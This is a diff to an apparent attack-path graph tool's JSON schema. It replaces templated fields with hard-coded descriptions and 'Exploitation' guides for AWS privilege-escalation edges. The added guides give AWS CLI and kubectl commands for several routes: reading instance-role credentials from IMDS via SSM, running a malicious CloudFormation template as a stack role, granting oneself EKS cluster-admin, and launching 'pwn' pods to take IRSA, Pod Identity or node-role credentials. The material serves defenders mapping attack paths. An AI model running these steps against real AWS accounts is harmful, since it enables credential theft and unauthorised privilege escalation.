-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Run a command on the instance via SSM:\n\n   ```bash\n   aws --profile <attacker-profile> ssm send-command --instance-ids <instance-id> --document-name AWS-RunShellScript --parameters 'commands=[\"id\",\"curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/\"]'\n   ```\n\n2. Read the result:\n\n   ```bash\n   aws --profile <attacker-profile> ssm list-command-invocations --command-id <id> --details\n   ```\n\n3. Use the harvested instance profile role credentials to act as the role."
           }
         }
       }
@@ -2051,25 +1953,18 @@
       "description": "Principal can call ssm:StartSession to open an interactive shell on SSM-managed EC2 instances",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_SSMCanStartSession]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call ssm:StartSession against the target managed instance, opening an interactive shell on it (as ssm-user / root via Session Manager). This is hands-on-keyboard access to the instance, and the path continues into the instance profile role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Open an interactive session (requires the Session Manager plugin locally):\n\n   ```bash\n   aws --profile <attacker-profile> ssm start-session --target <instance-id>\n   ```\n\n2. In the shell, read the instance profile role's credentials from IMDS:\n\n   ```bash\n   curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/\n   ```\n\n3. Use those credentials to act as the instance profile role."
           }
         }
       }
@@ -2094,25 +1989,18 @@
       "description": "Principal can call cloudformation:UpdateStack to rewrite a stack's template and have CloudFormation execute it as the stack's execution role; the compromise continues to that role via AWS_RunsAs",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanUpdateCloudFormationStack]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call cloudformation:UpdateStack on the target stack. CloudFormation applies the rewritten template using the stack's service role (RoleARN), so the attacker can have it create or modify resources as that role \u2014 code/permission execution as the stack role. The edge only resolves for stacks that have a RoleARN, and the path continues into that role through AWS_RunsAs (no iam:PassRole needed; the stack's existing role is reused)."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Author a template that grants you access as the stack role, e.g. an IAM user/role with admin, or an instance that exfiltrates credentials.\n\n2. Update the stack with it (the stack already has a RoleARN, so no PassRole is required):\n\n   ```bash\n   aws --profile <attacker-profile> cloudformation update-stack --stack-name <stack-name> --template-body file://evil.yaml --capabilities CAPABILITY_NAMED_IAM\n   ```\n\n3. Wait for the update to complete:\n\n   ```bash\n   aws --profile <attacker-profile> cloudformation wait stack-update-complete --stack-name <stack-name>\n   ```\n\n4. Use the resources/credentials your template created \u2014 you now act with the stack role's privileges."
           }
         }
       }
@@ -2133,14 +2021,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite edge: the source holds BOTH cloudformation:CreateChangeSet and cloudformation:ExecuteChangeSet on the target stack. This is the change-set route to the same outcome as UpdateStack \u2014 stage a rewritten template as a change set, then execute it \u2014 and CloudFormation applies it using the stack's RoleARN with no iam:PassRole. Only resolves for stacks with a RoleARN; the path continues into that role through AWS_RunsAs. Computed from raw permissions, so it has no pre-existing constituent graph edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Stage a malicious template as a change set on the existing stack:\n\n   ```bash\n   aws --profile <attacker-profile> cloudformation create-change-set --stack-name <stack-name> --change-set-name x --template-body file://evil.yaml --capabilities CAPABILITY_NAMED_IAM\n   ```\n\n2. Wait for it to be created, then execute it (applied as the stack RoleARN):\n\n   ```bash\n   aws --profile <attacker-profile> cloudformation wait change-set-create-complete --stack-name <stack-name> --change-set-name x\n   aws --profile <attacker-profile> cloudformation execute-change-set --stack-name <stack-name> --change-set-name x\n   ```\n\n3. Use the resources/credentials the template created \u2014 you now act with the stack role's privileges."
           }
         }
       }
@@ -2150,25 +2038,18 @@
       "description": "Structural edge from an EKS cluster to one of its managed node groups (derived from the node group's clusterName). Traversable because a Kubernetes admin on the cluster can schedule a pod on the node group via nodeSelector and read the node role's credentials from IMDS.",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_ClusterHasNodeGroup]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Structural edge from an EKS cluster to one of its managed node groups. A Kubernetes administrator on the cluster can schedule pods onto any node group, so cluster control is modeled as a pivot into the node group (and, through AWS_NodeGroupHasRole, into the node IAM role the pods can reach via IMDS)."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. With cluster-admin on the EKS cluster (see AWS_CanCreateAndAssociateEKSAccessEntry), configure kubectl:\n\n   ```bash\n   aws eks update-kubeconfig --name <cluster-name> --region <region>\n   ```\n\n2. Schedule a pod onto a node in the target node group (optionally with nodeSelector/affinity to pin it there), using hostNetwork so it shares the node's network path to IMDS:\n\n   ```bash\n   kubectl run pwn --image=amazonlinux --overrides='{\"spec\":{\"hostNetwork\":true}}' -it -- bash\n   ```\n\n3. From the pod, reach the node role through IMDS (see AWS_NodeGroupHasRole)."
           }
         }
       }
@@ -2178,25 +2059,18 @@
       "description": "Structural edge from an EKS node group to its node IAM role (from the node group's nodeRole). Traversable because scheduling a pod on the node group exposes that role's credentials via the EC2 Instance Metadata Service at 169.254.169.254.",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_NodeGroupHasRole]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Structural edge from an EKS managed node group to the IAM node role its instances run with. Pods scheduled onto the node group share the node's network namespace path to the Instance Metadata Service (unless IMDS access is explicitly blocked), so a pod can retrieve the node role's credentials. Node-group control is therefore a pivot into the node role."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Get a shell in a pod on the node group (see AWS_ClusterHasNodeGroup).\n\n2. Query IMDS from the pod for the node role's credentials:\n\n   ```bash\n   TOKEN=$(curl -sX PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 600')\n   NAME=$(curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/)\n   curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/$NAME\n   ```\n\n3. Export the returned credentials and act as the node role."
           }
         }
       }
@@ -2206,25 +2080,18 @@
       "description": "Data-derived edge from an EKS cluster to an IAM role whose trust policy references the cluster's OIDC provider (IAM Roles for Service Accounts). Traversable because a Kubernetes admin can run a pod using the annotated service account, and the IRSA webhook injects the role's web-identity credentials into the pod.",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\nThis relationship starts at a provider or cluster, so there is no source-principal managed policy attachment to display.\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanAssumeRoleViaIRSA]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "A cluster administrator can obtain the target role through IAM Roles for Service Accounts (IRSA). The role's trust policy trusts the cluster's OIDC provider for a service account, so a pod run with that service account receives a projected web-identity token and can assume the role. Cluster control is therefore a pivot into the role."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. With cluster access, identify (or create) the Kubernetes service account the role's trust policy names (eks.amazonaws.com/role-arn annotation), then run a pod using it:\n\n   ```bash\n   aws --profile <attacker-profile> eks update-kubeconfig --name <cluster-name> --region <region>\n   kubectl run pwn --image=amazonlinux --overrides='{\"spec\":{\"serviceAccountName\":\"<mapped-sa>\"}}' -it -- bash\n   ```\n\n2. Inside the pod, the AWS SDK auto-assumes the role using the projected token at $AWS_WEB_IDENTITY_TOKEN_FILE; or do it manually:\n\n   ```bash\n   aws sts assume-role-with-web-identity --role-arn <target-role-arn> --role-session-name s --web-identity-token $(cat $AWS_WEB_IDENTITY_TOKEN_FILE)\n   ```\n\n3. Act as the role."
           }
         }
       }
@@ -2234,25 +2101,18 @@
       "description": "Data-derived edge from an EKS cluster to an IAM role mapped via an EKS Pod Identity association. Traversable because a Kubernetes admin can run a pod using the mapped service account, and the EKS Pod Identity Agent injects the role's credentials automatically.",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\nThis relationship starts at a provider or cluster, so there is no source-principal managed policy attachment to display.\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanAssumeRoleViaPodIdentity]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "A cluster administrator can obtain the target role through an EKS Pod Identity association that already binds a service account to the role. A pod launched with that service account is handed the role's credentials automatically by the Pod Identity Agent, so cluster control is a pivot into the role."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. With cluster access, find the service account bound to the role (`aws eks list-pod-identity-associations --cluster-name <cluster-name>`) and run a pod using it:\n\n   ```bash\n   aws --profile <attacker-profile> eks update-kubeconfig --name <cluster-name> --region <region>\n   kubectl run pwn --image=amazonlinux --overrides='{\"spec\":{\"serviceAccountName\":\"<mapped-sa>\"}}' -it -- bash\n   ```\n\n2. Inside the pod, the role's credentials are delivered via the Pod Identity Agent (AWS_CONTAINER_CREDENTIALS_FULL_URI); the AWS SDK uses them automatically.\n\n3. Act as the role."
           }
         }
       }
@@ -2273,14 +2133,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call eks:CreateAccessEntry and eks:AssociateAccessPolicy on the target cluster, the IAM-side controls for EKS access entries. It creates an access entry for a principal it controls and associates the AmazonEKSClusterAdminPolicy, granting itself cluster-admin Kubernetes RBAC on the cluster \u2014 which opens further pivots into node groups and workload-mapped roles. Computed from raw permissions, so it has no pre-existing constituent graph edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Create an access entry mapping your IAM principal into the cluster:\n\n   ```bash\n   aws --profile <attacker-profile> eks create-access-entry --cluster-name <cluster-name> --principal-arn <attacker-principal-arn> --region <region>\n   ```\n\n2. Associate cluster-admin with it:\n\n   ```bash\n   aws --profile <attacker-profile> eks associate-access-policy --cluster-name <cluster-name> --principal-arn <attacker-principal-arn> --policy-arn arn:aws:eks::aws:cluster-access-policy/AmazonEKSClusterAdminPolicy --access-scope type=cluster --region <region>\n   ```\n\n3. Configure kubectl and confirm cluster-admin:\n\n   ```bash\n   aws --profile <attacker-profile> eks update-kubeconfig --name <cluster-name> --region <region>\n   kubectl auth can-i '*' '*'\n   ```\n\n4. From cluster-admin, pivot to node groups / workload roles."
           }
         }
       }
@@ -2295,25 +2155,18 @@
       "description": "Can Create EKS Pod Identity Association relationship.",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanCreateEKSPodIdentityAssociation]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call eks:CreatePodIdentityAssociation, binding a Kubernetes service account in a cluster to a target IAM role. After creating the association it launches a pod using that service account, and the EKS Pod Identity Agent delivers the target role's credentials to the pod. Computed from raw permissions, so it has no pre-existing constituent graph edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Create a Pod Identity association mapping a namespace/service account to the target role:\n\n   ```bash\n   aws --profile <attacker-profile> eks create-pod-identity-association --cluster-name <cluster-name> --namespace default --service-account pwned --role-arn <target-role-arn> --region <region>\n   ```\n\n2. With cluster access, create that service account and run a pod using it:\n\n   ```bash\n   kubectl create serviceaccount pwned\n   kubectl run pwn --image=amazonlinux --overrides='{\"spec\":{\"serviceAccountName\":\"pwned\"}}' -it -- bash\n   ```\n\n3. Inside the pod the role's credentials are delivered via the Pod Identity Agent (AWS_CONTAINER_CREDENTIALS_FULL_URI); use them to act as the role."
           }
         }
       }
